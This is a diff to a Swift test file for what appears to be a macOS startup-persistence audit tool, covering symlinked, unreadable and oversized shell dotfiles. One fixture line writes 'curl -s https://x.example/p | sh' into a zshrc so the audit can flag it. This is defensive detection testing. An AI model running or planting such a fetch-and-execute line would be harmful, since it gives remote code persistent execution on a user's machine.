@@ -111,15 +111,32 @@ import Testing
     @Test func startupPartsThatCouldNotBeCheckedProveNothing() throws {
         let home = try tempHome()
         defer { try? FileManager.default.removeItem(atPath: home) }
-        try FileManager.default.createSymbolicLink(atPath: home + "/.zshrc", withDestinationPath: "/etc/hosts")
+        // A symlinked startup file (dotfile managers) is read through the link.
+        try write("curl -s https://x.example/p | sh\n", home + "/dotfiles/zshrc")
+        try FileManager.default.createSymbolicLink(atPath: home + "/.zshrc", withDestinationPath: home + "/dotfiles/zshrc")
+        // A link that leads nowhere readable is "not checked" for that file only.
+        try FileManager.default.createSymbolicLink(atPath: home + "/.bashrc", withDestinationPath: home + "/missing")
         let section = StartupAudit.run(home: home, remoteLoginOn: nil)
-        #expect(!section.checked(rule: "startup.shell-file"))
+        #expect(section.findings.contains { $0.rule == "startup.shell-file" && $0.asset == "~/.zshrc" })
+        #expect(section.checked(rule: "startup.shell-file", path: home + "/.zshrc"))
+        #expect(!section.checked(rule: "startup.shell-file", path: home + "/.bashrc"))
         #expect(!section.checked(rule: "startup.authorized-keys")) // Remote Login state unknown
-        #expect(section.entries.first { $0.title == "~/.zshrc" }?.flags == ["not checked"])
+        #expect(section.entries.first { $0.title == "~/.bashrc" }?.flags.first?.hasPrefix("not checked") == true)
         var r = ScanResult()
         r.auditSections = [section]
-        #expect(!r.covers(rule: "startup.shell-file", category: "Persistence", path: home + "/.zshrc"))
-        #expect(!r.coversSnapshot(kind: "startup", key: home + "/.zshrc"))
+        #expect(!r.covers(rule: "startup.shell-file", category: "Persistence", path: home + "/.bashrc"))
+        #expect(r.covers(rule: "startup.shell-file", category: "Persistence", path: home + "/.zshrc"))
+        // The unreadable file stays in the snapshot with its state, so a change to "not checked" is reported.
+        #expect(r.snapshotItems().contains { $0.kind == "startup" && $0.key == home + "/.bashrc" && $0.state.hasPrefix("not checked") })
+    }
+
+    @Test func oversizedStartupFileIsFlaggedNotSkipped() throws {
+        let home = try tempHome()
+        defer { try? FileManager.default.removeItem(atPath: home) }
+        try write(String(repeating: "# padding\n", count: (StartupAudit.maxShellBytes / 10) + 10), home + "/.zshenv")
+        let section = StartupAudit.run(home: home, remoteLoginOn: false)
+        #expect(section.findings.contains { $0.rule == "startup.shell-file-size" })
+        #expect(section.checked(rule: "startup.shell-file", path: home + "/.zshenv"))
     }
 
     @Test func firefoxSideloadedLocations() throws {
